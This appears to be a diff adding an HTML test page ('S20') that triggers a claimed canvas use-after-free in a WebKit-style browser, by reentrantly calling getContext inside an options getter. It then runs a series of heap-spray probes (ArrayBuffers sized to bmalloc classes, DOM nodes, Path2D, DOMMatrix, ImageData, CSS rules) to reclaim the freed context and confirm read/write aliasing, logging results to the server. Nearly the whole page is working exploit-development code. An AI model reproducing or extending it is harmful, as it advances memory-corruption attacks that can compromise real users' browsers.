@@ -1,0 +1,537 @@
+<!DOCTYPE html>
+<html>
+<head><meta charset="utf-8"><title>S20</title></head>
+<body style="background:#111;color:#0f0;font-family:monospace;padding:10px">
+<button id="b" onclick="go()" style="font-size:28px;padding:15px 40px;background:#f00;color:#fff;border:none">START</button>
+<div id="s" style="font-size:12px;margin-top:10px;white-space:pre;max-height:90vh;overflow-y:auto"></div>
+<script>
+function L(s){try{var x=new XMLHttpRequest();x.open("POST","/log",false);x.setRequestHeader("Content-Type","application/json");x.send('{"msg":"'+s.replace(/[\\"]/g,function(c){return '\\'+c;})+'"}');}catch(e){}}
+function S(s){var d=document.getElementById("s");d.textContent+=s+"\n";d.scrollTop=d.scrollHeight;}
+
+// Canvas UAF trigger — same as proven canvas-exploit
+function triggerUAF(){
+  var canvas=document.createElement("canvas");
+  canvas.width=64;canvas.height=64;
+
+  var uafCtx=null;
+  var opts={};
+  Object.defineProperty(opts,"alpha",{
+    get:function(){
+      uafCtx=canvas.getContext("2d");
+      return true;
+    }
+  });
+
+  try{
+    canvas.getContext("bitmaprenderer",opts);
+  }catch(e){}
+
+  return {canvas:canvas, dCtx:uafCtx};
+}
+
+// Determine if dCtx is dangling (freed)
+// After UAF, the canvas has bitmaprenderer context, not 2d
+// dCtx points to freed memory
+function isDangling(uaf){
+  if(!uaf.dCtx) return false;
+  // If canvas now has bitmaprenderer, our 2d context is dangling
+  try{
+    var ctx2=uaf.canvas.getContext("2d");
+    // If we get null, canvas already has bitmaprenderer -> dCtx is dangling
+    return ctx2===null;
+  }catch(e){return true;}
+}
+
+function go(){
+  document.getElementById("b").style.display="none";
+  L("=== S20: Cross-Type Spray via Canvas UAF ===");
+  S("running...");
+  probeA();
+}
+
+// ====== PROBE A: Determine object size by spray overlap ======
+// Trigger UAF, then spray objects of DIFFERENT types (not Canvas2D)
+// to reclaim the freed CanvasRenderingContext2DBase memory.
+// Then access through dCtx — if we get unexpected values, we overlapped.
+function probeA(){
+  L("--- A: UAF + measure baseline ---");
+  try{
+    // First trigger UAF and spray with Canvas2D (known working)
+    var uaf=triggerUAF();
+    if(!uaf.dCtx){L("A: no dCtx");probeB();return;}
+    L("A: UAF triggered, dCtx exists");
+
+    // Spray Canvas2D to reclaim
+    var sprayCanvases=[];
+    for(var i=0;i<40;i++){
+      var c=document.createElement("canvas");
+      c.width=64;c.height=64;
+      var ctx=c.getContext("2d");
+      ctx.lineWidth=7777+i;
+      ctx.globalAlpha=0.123;
+      ctx.lineDashOffset=9999;
+      sprayCanvases.push({c:c,ctx:ctx});
+    }
+
+    // Check which spray canvas we landed on
+    var lw=uaf.dCtx.lineWidth;
+    L("A: dCtx.lineWidth="+lw);
+    L("A: dCtx.globalAlpha="+uaf.dCtx.globalAlpha);
+    L("A: dCtx.lineDashOffset="+uaf.dCtx.lineDashOffset);
+
+    if(lw>=7777&&lw<7777+40){
+      var idx=lw-7777;
+      L("A: *** ALIAS CONFIRMED at spray["+idx+"] ***");
+
+      // Now we know the offset. Record baseline values
+      var vCtx=sprayCanvases[idx].ctx;
+      L("A: vCtx.lineWidth="+vCtx.lineWidth);
+
+      // Test bidirectional R/W
+      uaf.dCtx.lineWidth=31337;
+      L("A: set dCtx.lineWidth=31337, vCtx reads="+vCtx.lineWidth);
+      vCtx.lineWidth=42;
+      L("A: set vCtx.lineWidth=42, dCtx reads="+uaf.dCtx.lineWidth);
+
+      // Now read ALL accessible fields to understand memory layout
+      L("A: --- Full state dump via dCtx ---");
+      var fields=[
+        "lineWidth","lineCap","lineJoin","miterLimit",
+        "globalAlpha","globalCompositeOperation",
+        "shadowOffsetX","shadowOffsetY","shadowBlur","shadowColor",
+        "fillStyle","strokeStyle",
+        "lineDashOffset","font","textAlign","textBaseline",
+        "direction","imageSmoothingEnabled","imageSmoothingQuality"
+      ];
+      for(var i=0;i<fields.length;i++){
+        try{
+          var val=uaf.dCtx[fields[i]];
+          L("A: ."+fields[i]+"="+JSON.stringify(val));
+        }catch(e){L("A: ."+fields[i]+" ERR: "+e.message);}
+      }
+
+      // Read transform
+      try{
+        var t=uaf.dCtx.getTransform();
+        L("A: transform=["+t.a+","+t.b+","+t.c+","+t.d+","+t.e+","+t.f+"]");
+      }catch(e){L("A: getTransform ERR: "+e.message);}
+
+      // Read lineDash
+      try{
+        var ld=uaf.dCtx.getLineDash();
+        L("A: lineDash="+JSON.stringify(ld));
+      }catch(e){L("A: getLineDash ERR: "+e.message);}
+
+    }else{
+      L("A: spray miss (lineWidth="+lw+")");
+    }
+
+    // Cleanup
+    sprayCanvases=null;
+    probeB();
+  }catch(e){L("A: err: "+e);probeB();}
+}
+
+// ====== PROBE B: Cross-type spray with ArrayBuffer objects ======
+// Instead of Canvas2D, spray ArrayBuffer objects to reclaim freed memory
+// ArrayBuffer internal (JSCell) might overlap with CanvasRenderingContext2DBase
+function probeB(){
+  L("--- B: UAF + ArrayBuffer spray (cross-type) ---");
+  try{
+    var uaf=triggerUAF();
+    if(!uaf.dCtx){L("B: no dCtx");probeC();return;}
+
+    // Spray ArrayBuffers of various sizes to try to reclaim freed ctx
+    var abSpray={};
+    var sizes=[32,48,64,80,96,112,128,144,160,176,192,208,224,240,256,
+               288,320,352,384,448,512,640,768,1024,1536,2048];
+    for(var si=0;si<sizes.length;si++){
+      var sz=sizes[si];
+      var arr=[];
+      for(var i=0;i<30;i++){
+        var ab=new ArrayBuffer(sz);
+        var v=new Uint8Array(ab);
+        for(var j=0;j<sz;j++) v[j]=0xAA;
+        arr.push({ab:ab,v:v});
+      }
+      abSpray[sz]=arr;
+    }
+
+    // Now try to read through dCtx — if memory reclaimed by AB,
+    // we should see 0xAA pattern or garbage instead of canvas defaults
+    try{
+      var lw=uaf.dCtx.lineWidth;
+      L("B: dCtx.lineWidth="+lw+" (default 1.0)");
+      var ga=uaf.dCtx.globalAlpha;
+      L("B: dCtx.globalAlpha="+ga+" (default 1.0)");
+      var fs=uaf.dCtx.fillStyle;
+      L("B: dCtx.fillStyle="+JSON.stringify(fs)+" (default #000000)");
+      var ldo=uaf.dCtx.lineDashOffset;
+      L("B: dCtx.lineDashOffset="+ldo+" (default 0)");
+      var sox=uaf.dCtx.shadowOffsetX;
+      L("B: dCtx.shadowOffsetX="+sox+" (default 0)");
+      var soy=uaf.dCtx.shadowOffsetY;
+      L("B: dCtx.shadowOffsetY="+soy+" (default 0)");
+
+      // If any value is unusual, cross-type confusion happened!
+      if(lw!==1||ga!==1||ldo!==0||sox!==0||soy!==0){
+        L("B: *** CROSS-TYPE DETECTED! ***");
+        L("B: lineWidth="+lw+" globalAlpha="+ga);
+
+        // Try to read the transform (might contain pointer data)
+        try{
+          var t=uaf.dCtx.getTransform();
+          L("B: transform=["+t.a+","+t.b+","+t.c+","+t.d+","+t.e+","+t.f+"]");
+        }catch(e){L("B: getTransform ERR: "+e.message);}
+      }else if(fs!=="#000000"){
+        L("B: *** fillStyle changed: "+fs+" ***");
+      }else{
+        L("B: defaults intact (AB didn't reclaim ctx memory)");
+      }
+    }catch(e){
+      L("B: dCtx access CRASHED: "+e.message);
+      L("B: *** CRASH = cross-type overlap destroyed vtable! ***");
+    }
+
+    abSpray=null;
+    probeC();
+  }catch(e){L("B: err: "+e);probeC();}
+}
+
+// ====== PROBE C: Cross-type spray with DOM elements ======
+// HTMLElement internals might overlap with freed ctx
+function probeC(){
+  L("--- C: UAF + DOM element spray ---");
+  try{
+    var uaf=triggerUAF();
+    if(!uaf.dCtx){L("C: no dCtx");probeD();return;}
+
+    // Spray DOM elements
+    var container=document.createElement("div");
+    container.style.display="none";
+    document.body.appendChild(container);
+
+    var elements=[];
+    for(var i=0;i<200;i++){
+      var el=document.createElement("div");
+      el.id="spray_"+i;
+      el.className="spray_class_"+i;
+      el.setAttribute("data-idx",String(i));
+      el.textContent="SPRAY_DATA_"+i;
+      container.appendChild(el);
+      elements.push(el);
+    }
+    L("C: sprayed "+elements.length+" div elements");
+
+    try{
+      var lw=uaf.dCtx.lineWidth;
+      var ga=uaf.dCtx.globalAlpha;
+      var fs=uaf.dCtx.fillStyle;
+      L("C: lineWidth="+lw+" globalAlpha="+ga+" fillStyle="+JSON.stringify(fs));
+
+      if(lw!==1||ga!==1){
+        L("C: *** CROSS-TYPE! lineWidth="+lw+" ***");
+      }else{
+        L("C: defaults intact (DOM elements didn't reclaim ctx)");
+      }
+    }catch(e){
+      L("C: dCtx CRASHED: "+e.message+" *** CROSS-TYPE CRASH ***");
+    }
+
+    document.body.removeChild(container);
+    probeD();
+  }catch(e){L("C: err: "+e);probeD();}
+}
+
+// ====== PROBE D: Cross-type spray with Path2D ======
+// Path2D objects have internal SkPath which is allocated via fastMalloc
+function probeD(){
+  L("--- D: UAF + Path2D spray ---");
+  try{
+    var uaf=triggerUAF();
+    if(!uaf.dCtx){L("D: no dCtx");probeE();return;}
+
+    var paths=[];
+    for(var i=0;i<200;i++){
+      var p=new Path2D();
+      p.rect(0,0,100+i,100+i);
+      p.arc(50,50,25,0,Math.PI*2);
+      p.moveTo(0,0);p.lineTo(100,100);
+      paths.push(p);
+    }
+    L("D: sprayed "+paths.length+" Path2D objects");
+
+    try{
+      var lw=uaf.dCtx.lineWidth;
+      var ga=uaf.dCtx.globalAlpha;
+      L("D: lineWidth="+lw+" globalAlpha="+ga);
+      if(lw!==1||ga!==1) L("D: *** CROSS-TYPE! ***");
+      else L("D: defaults intact");
+    }catch(e){
+      L("D: dCtx CRASHED: "+e.message+" *** CROSS-TYPE CRASH ***");
+    }
+
+    probeE();
+  }catch(e){L("D: err: "+e);probeE();}
+}
+
+// ====== PROBE E: Cross-type spray with DOMMatrix ======
+// DOMMatrix has known float64 layout (a,b,c,d,e,f + is2D flag)
+function probeE(){
+  L("--- E: UAF + DOMMatrix spray ---");
+  try{
+    var uaf=triggerUAF();
+    if(!uaf.dCtx){L("E: no dCtx");probeF();return;}
+
+    var matrices=[];
+    for(var i=0;i<200;i++){
+      var m=new DOMMatrix([1.1+i*0.001, 2.2, 3.3, 4.4, 5.5, 6.6]);
+      matrices.push(m);
+    }
+    L("E: sprayed "+matrices.length+" DOMMatrix objects");
+
+    try{
+      var lw=uaf.dCtx.lineWidth;
+      var ga=uaf.dCtx.globalAlpha;
+      L("E: lineWidth="+lw+" globalAlpha="+ga);
+      if(lw!==1||ga!==1) L("E: *** CROSS-TYPE! lineWidth="+lw+" ***");
+      else L("E: defaults intact");
+
+      // Even if lineWidth is default, try reading transform
+      // (might be corrupted from DOMMatrix overlap)
+      var t=uaf.dCtx.getTransform();
+      L("E: transform=["+t.a+","+t.b+","+t.c+","+t.d+","+t.e+","+t.f+"]");
+      if(t.a!==1||t.b!==0||t.c!==0||t.d!==1||t.e!==0||t.f!==0){
+        L("E: *** TRANSFORM CORRUPTED! ***");
+      }
+    }catch(e){
+      L("E: dCtx CRASHED: "+e.message+" *** CROSS-TYPE CRASH ***");
+    }
+
+    probeF();
+  }catch(e){L("E: err: "+e);probeF();}
+}
+
+// ====== PROBE F: Cross-type spray with ImageData ======
+function probeF(){
+  L("--- F: UAF + ImageData spray ---");
+  try{
+    var uaf=triggerUAF();
+    if(!uaf.dCtx){L("F: no dCtx");probeG();return;}
+
+    var tmpC=document.createElement("canvas");tmpC.width=16;tmpC.height=16;
+    var tmpCtx=tmpC.getContext("2d");
+    var imgDatas=[];
+    for(var i=0;i<200;i++){
+      var id=tmpCtx.createImageData(16,16);
+      for(var j=0;j<id.data.length;j++) id.data[j]=0xCC;
+      imgDatas.push(id);
+    }
+    L("F: sprayed "+imgDatas.length+" ImageData 16x16");
+
+    try{
+      var lw=uaf.dCtx.lineWidth;
+      var ga=uaf.dCtx.globalAlpha;
+      L("F: lineWidth="+lw+" globalAlpha="+ga);
+      if(lw!==1||ga!==1) L("F: *** CROSS-TYPE! ***");
+      else L("F: defaults intact");
+    }catch(e){
+      L("F: dCtx CRASHED: "+e.message+" *** CROSS-TYPE CRASH ***");
+    }
+
+    probeG();
+  }catch(e){L("F: err: "+e);probeG();}
+}
+
+// ====== PROBE G: Spray with CSS rules (style element + many rules) ======
+function probeG(){
+  L("--- G: UAF + CSS rules spray ---");
+  try{
+    var uaf=triggerUAF();
+    if(!uaf.dCtx){L("G: no dCtx");probeH();return;}
+
+    var style=document.createElement("style");
+    var rules="";
+    for(var i=0;i<200;i++){
+      rules+=".s"+i+"{color:rgb("+i+","+(i+1)+","+(i+2)+");font-size:"+(10+i)+"px;transform:rotate("+i+"deg);}\n";
+    }
+    style.textContent=rules;
+    document.head.appendChild(style);
+    document.body.offsetHeight;
+    L("G: sprayed 200 CSS rules");
+
+    try{
+      var lw=uaf.dCtx.lineWidth;
+      var ga=uaf.dCtx.globalAlpha;
+      L("G: lineWidth="+lw+" globalAlpha="+ga);
+      if(lw!==1||ga!==1) L("G: *** CROSS-TYPE! ***");
+      else L("G: defaults intact");
+    }catch(e){
+      L("G: dCtx CRASHED: "+e.message+" *** CROSS-TYPE CRASH ***");
+    }
+
+    document.head.removeChild(style);
+    probeH();
+  }catch(e){L("G: err: "+e);probeH();}
+}
+
+// ====== PROBE H: Spray with JS objects (Map, Set, RegExp, Error) ======
+function probeH(){
+  L("--- H: UAF + JS object spray ---");
+  try{
+    var uaf=triggerUAF();
+    if(!uaf.dCtx){L("H: no dCtx");probeI();return;}
+
+    var objects=[];
+    for(var i=0;i<50;i++){
+      objects.push(new Map([[i, "val_"+i], [i+1000, new ArrayBuffer(16)]]));
+      objects.push(new Set([i, i+1, i+2, "str_"+i]));
+      objects.push(new RegExp("pattern_"+i+"_[a-z]+","gi"));
+      objects.push(new Error("err_"+i));
+    }
+    L("H: sprayed "+objects.length+" JS objects (Map/Set/RegExp/Error)");
+
+    try{
+      var lw=uaf.dCtx.lineWidth;
+      var ga=uaf.dCtx.globalAlpha;
+      L("H: lineWidth="+lw+" globalAlpha="+ga);
+      if(lw!==1||ga!==1) L("H: *** CROSS-TYPE! ***");
+      else L("H: defaults intact");
+    }catch(e){
+      L("H: dCtx CRASHED: "+e.message+" *** CROSS-TYPE CRASH ***");
+    }
+
+    probeI();
+  }catch(e){L("H: err: "+e);probeI();}
+}
+
+// ====== PROBE I: Measure freed context size ======
+// Use different canvas sizes to see if freed context size varies
+function probeI(){
+  L("--- I: Measure context size by spray sweep ---");
+  try{
+    // Try UAF with different canvas sizes
+    var canvasSizes=[1,8,16,32,64,128];
+    for(var ci=0;ci<canvasSizes.length;ci++){
+      var sz=canvasSizes[ci];
+      var canvas=document.createElement("canvas");
+      canvas.width=sz;canvas.height=sz;
+
+      var uafCtx=null;
+      var opts={};
+      Object.defineProperty(opts,"alpha",{
+        get:function(){
+          uafCtx=canvas.getContext("2d");
+          return true;
+        }
+      });
+      try{canvas.getContext("bitmaprenderer",opts);}catch(e){}
+      if(!uafCtx){L("I: "+sz+"x"+sz+" no ctx");continue;}
+
+      // Spray ArrayBuffers of EXACT bmalloc size classes
+      // bmalloc size classes: 16,32,48,64,80,96,112,128,160,192,224,256,
+      //   320,384,448,512,640,768,1024,1280,1536,2048,...
+      var abSpray={};
+      var bmallocSizes=[16,32,48,64,80,96,112,128,160,192,224,256,
+                        320,384,448,512,640,768,1024,1280,1536,2048,
+                        2560,3072,4096];
+      for(var si=0;si<bmallocSizes.length;si++){
+        var bsz=bmallocSizes[si];
+        var arr=[];
+        for(var i=0;i<20;i++){
+          var ab=new ArrayBuffer(bsz);
+          var v=new Uint8Array(ab);
+          for(var j=0;j<bsz;j++) v[j]=0x41+(ci&0xF);
+          arr.push({ab:ab,v:v});
+        }
+        abSpray[bsz]=arr;
+      }
+
+      try{
+        var lw=uafCtx.lineWidth;
+        var ga=uafCtx.globalAlpha;
+        if(lw!==1||ga!==1){
+          L("I: "+sz+"x"+sz+" *** CROSS-TYPE! lineWidth="+lw+" globalAlpha="+ga+" ***");
+          // Check which size class hit
+          for(var bsz in abSpray){
+            var arr=abSpray[bsz];
+            for(var i=0;i<arr.length;i++){
+              var v=arr[i].v;
+              var changed=false;
+              for(var j=0;j<v.length;j++){
+                if(v[j]!==(0x41+(ci&0xF))){changed=true;break;}
+              }
+              if(changed){
+                L("I: HIT at bmallocSize="+bsz+" buf="+i);
+                break;
+              }
+            }
+          }
+        }else{
+          L("I: "+sz+"x"+sz+" defaults intact");
+        }
+      }catch(e){
+        L("I: "+sz+"x"+sz+" CRASHED: "+e.message);
+      }
+
+      abSpray=null;
+    }
+    probeJ();
+  }catch(e){L("I: err: "+e);probeJ();}
+}
+
+// ====== PROBE J: Canvas UAF + FinalizationRegistry detection ======
+function probeJ(){
+  L("--- J: UAF + FinalizationRegistry ---");
+  try{
+    var freed=false;
+    var fr=new FinalizationRegistry(function(val){
+      L("J: *** WEAK REF COLLECTED: "+val+" ***");
+      freed=true;
+    });
+
+    var uaf=triggerUAF();
+    if(!uaf.dCtx){L("J: no dCtx");finish();return;}
+
+    // Register the dangling context
+    fr.register(uaf.dCtx,"dCtx");
+    L("J: registered dCtx in FinalizationRegistry");
+
+    // Also try WeakRef
+    var wr=new WeakRef(uaf.dCtx);
+    L("J: WeakRef created, deref="+!!wr.deref());
+
+    // Try to force GC
+    for(var r=0;r<20;r++){
+      var tmp=[];
+      for(var i=0;i<500;i++) tmp.push(new ArrayBuffer(4096));
+      tmp=null;
+    }
+
+    L("J: after GC pressure, WeakRef.deref()="+!!wr.deref());
+    L("J: freed="+freed);
+
+    // Check if dCtx is still accessible
+    try{
+      var lw=uaf.dCtx.lineWidth;
+      L("J: dCtx still alive, lineWidth="+lw);
+    }catch(e){
+      L("J: dCtx DEAD: "+e.message);
+    }
+
+    // Wait and check again
+    setTimeout(function(){
+      L("J: delayed check: WeakRef="+!!wr.deref()+" freed="+freed);
+      finish();
+    },500);
+  }catch(e){L("J: err: "+e);finish();}
+}
+
+function finish(){
+  S("ALL DONE");
+  L("=== S20 DONE ===");
+  try{var x=new XMLHttpRequest();x.open("POST","/report",false);x.setRequestHeader("Content-Type","application/json");x.send('{"type":"s20"}');}catch(e){}
+}
+</script>
+</body>
+</html>
